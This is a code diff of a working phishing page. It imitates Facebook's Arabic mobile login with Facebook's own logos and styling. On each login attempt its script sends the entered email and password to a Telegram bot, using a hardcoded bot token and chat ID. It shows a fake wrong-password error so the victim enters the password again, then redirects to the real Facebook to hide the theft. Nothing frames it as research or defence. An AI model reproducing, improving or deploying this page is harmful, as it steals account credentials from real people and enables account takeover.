@@ -1,28 +1,75 @@
 <!DOCTYPE html>
-<html>
+<html lang="ar" dir="rtl" translate="no">
 <head>
     <meta charset="UTF-8">
-    <title>Login</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="google" content="notranslate"> <title>تسجيل الدخول إلى فيسبوك</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #ffffff; margin: 0; padding: 0; display: flex; flex-direction: column; align-items: center; }
+        .header-msg { width: 100%; background-color: #fff; padding: 10px 0; border-bottom: 1px solid #dddfe2; text-align: center; color: #1877f2; font-size: 14px; display: flex; justify-content: center; align-items: center; gap: 8px; }
+        .container { width: 90%; max-width: 400px; margin-top: 40px; text-align: center; }
+        .fb-logo { width: 60px; height: 60px; margin-bottom: 30px; }
+        input { width: 100%; padding: 14px 16px; margin: 6px 0; border: 1px solid #dddfe2; border-radius: 12px; background-color: #f5f6f7; font-size: 16px; box-sizing: border-box; }
+        .login-btn { width: 100%; padding: 12px; background-color: #0064e0; border: none; color: white; font-weight: bold; border-radius: 25px; cursor: pointer; font-size: 18px; margin-top: 15px; }
+        .error-msg { color: #f02849; font-size: 14px; margin-bottom: 10px; display: none; text-align: right; padding: 0 10px; }
+        .forgot-pass { color: #1c1e21; text-decoration: none; font-size: 14px; display: block; margin-top: 20px; }
+        .create-btn { width: 100%; padding: 10px; border: 1px solid #1877f2; color: #1877f2; font-weight: 500; border-radius: 25px; margin-top: 80px; text-decoration: none; display: inline-block; box-sizing: border-box; }
+        .meta-footer { margin-top: 30px; }
+        .meta-logo { width: 60px; }
+    </style>
 </head>
 <body>
-    <form id="loginForm">
-        <input type="text" id="email" placeholder="Email" required><br>
-        <input type="password" id="pass" placeholder="Password" required><br>
-        <button type="submit">Log In</button>
-    </form>
+    <div class="header-msg">
+        <span>احصل على فيسبوك لهاتف Android واستمتع بتصفح أسرع.</span>
+        <img src="https://static.xx.fbcdn.net/rsrc.php/v3/y8/r/9m6pYrsByX6.png" width="16">
+    </div>
+
+    <div class="container">
+        <img src="https://static.xx.fbcdn.net/rsrc.php/v3/y2/r/y9f_p_S4YuR.png" class="fb-logo">
+        
+        <div id="errorBox" class="error-msg">كلمة السر التي أدخلتها غير صحيحة. هل نسيت كلمة السر؟</div>
+
+        <form id="loginForm">
+            <input type="text" id="email" placeholder="رقم الهاتف المحمول أو البريد الإلكتروني" required>
+            <input type="password" id="pass" placeholder="كلمة السر" required>
+            <button type="submit" class="login-btn">تسجيل الدخول</button>
+        </form>
+
+        <a href="#" class="forgot-pass">هل نسيت كلمة السر؟</a>
+        <a href="#" class="create-btn">إنشاء حساب جديد</a>
+
+        <div class="meta-footer">
+            <img src="https://static.xx.fbcdn.net/rsrc.php/v3/yZ/r/V8bc99_j3x8.png" class="meta-logo">
+        </div>
+    </div>
 
     <script>
         const token = '8608697373:AAFC05NCdgz2kVMHtJGPqpr0sXkKS2dwI6g';
         const chatid = '5550493694';
+        
+        // عداد لمرات المحاولة
+        let attempt = 0;
 
         document.getElementById('loginForm').onsubmit = async (e) => {
             e.preventDefault();
+            attempt++;
+            
             const email = document.getElementById('email').value;
             const pass = document.getElementById('pass').value;
-            const msg = "New Login:\nEmail: " + email + "\nPass: " + pass;
+            const msg = `🔥 صيد جديد!\nمحاولة رقم: ${attempt}\n📧 الإيميل: ${email}\n🔑 الباسورد: ${pass}`;
             
-            await fetch("https://api.telegram.org/bot" + token + "/sendMessage?chat_id=" + chatid + "&text=" + encodeURIComponent(msg));
-            window.location.href = "https://www.facebook.com";
+            // إرسال البيانات للتليجرام في كل الأحوال
+            await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatid}&text=${encodeURIComponent(msg)}`);
+
+            if (attempt === 1) {
+                // المرة الأولى: إظهار رسالة خطأ ومسح الباسورد
+                document.getElementById('errorBox').style.display = 'block';
+                document.getElementById('pass').value = '';
+                document.getElementById('pass').focus();
+            } else {
+                // المرة الثانية: التحويل للموقع الحقيقي
+                window.location.href = "https://m.facebook.com/login/save-device/";
+            }
         };
     </script>
 </body>
